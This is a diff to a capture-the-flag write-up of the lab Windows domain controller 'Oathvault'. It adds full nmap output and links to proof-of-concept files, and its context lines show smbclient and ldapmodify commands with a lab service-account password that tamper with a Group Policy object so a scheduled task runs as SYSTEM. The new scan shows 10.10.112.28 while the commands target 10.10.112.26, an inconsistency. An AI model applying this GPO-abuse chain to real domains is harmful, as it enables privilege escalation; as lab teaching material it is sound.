@@ -11,7 +11,10 @@ Oathvault is a medium Windows domain controller with a small webmail portal on p
 ## Recon
 
 ```bash
-$ nmap -Pn -p- --min-rate 2000 -T4 10.10.112.26
+# Nmap 7.98 scan initiated Sun Dec 13 17:05:07 2026 as: nmap -Pn -p- --min-rate 2000 -T4 -oN nmap_full.txt 10.10.112.28
+Nmap scan report for 10.10.112.28
+Host is up (0.22s latency).
+Not shown: 65514 filtered tcp ports (no-response)
 PORT      STATE SERVICE
 53/tcp    open  domain
 88/tcp    open  kerberos-sec
@@ -22,12 +25,23 @@ PORT      STATE SERVICE
 464/tcp   open  kpasswd5
 593/tcp   open  http-rpc-epmap
 636/tcp   open  ldapssl
-3268/tcp   open  globalcatLDAP
-3269/tcp   open  globalcatLDAPssl
+3268/tcp  open  globalcatLDAP
+3269/tcp  open  globalcatLDAPssl
 5985/tcp  open  wsman
-9389/tcp   open  adws
+9389/tcp  open  adws
 10000/tcp open  snet-sensor-mgmt
+49458/tcp open  unknown
+49459/tcp open  unknown
+49469/tcp open  unknown
+49478/tcp open  unknown
+49664/tcp open  unknown
+49667/tcp open  unknown
+49669/tcp open  unknown
+
+# Nmap done at Sun Dec 13 17:06:13 2026 -- 1 IP address (1 host up) scanned in 65.91 seconds
 ```
+
+The reverse name on this address is a stale platform PTR from an earlier spawn on the same lab IP, so we go by the IP and the service set.
 
 The host is a domain controller, and port 10000 is webmail.
 
@@ -122,6 +136,8 @@ Two supporting files. A minimal GPT.INI at the GPO root, and an LDAP modify that
 Version=131082
 ```
 
+<strong>Download:</strong> [GPT.INI](https://raw.githubusercontent.com/1nt1m4cy/CTFs/main/Nestcon/poc/oathvault/GPT.INI)
+
 ```bash
 dn: CN={15ACD939-B1FA-4223-9284-EC95A8932E44},CN=Policies,CN=System,DC=oathvault,DC=ulfr
 changetype: modify
@@ -142,6 +158,10 @@ $ smbclient //10.10.112.26/SYSVOL -U 'oathvault.ulfr\svc_policy%SvcPol-Wulf#2026
 $ ldapmodify -x -H ldap://10.10.112.26 -D 'svc_policy@oathvault.ulfr' -w 'SvcPol-Wulf#2026!' -f mod.ldif
 modifying entry "CN={15ACD939-B1FA-4223-9284-EC95A8932E44},CN=Policies,CN=System,DC=oathvault,DC=ulfr"
 ```
+
+<strong>Download:</strong> [mod.ldif](https://raw.githubusercontent.com/1nt1m4cy/CTFs/main/Nestcon/poc/oathvault/mod.ldif)
+
+<strong>Download:</strong> [ScheduledTasks.xml](https://raw.githubusercontent.com/1nt1m4cy/CTFs/main/Nestcon/poc/oathvault/ScheduledTasks.xml)
 
 Force a policy refresh as mira. The machine policy poll on this box runs every 20 seconds, and the Scheduled Tasks CSE applies the task as SYSTEM:
 
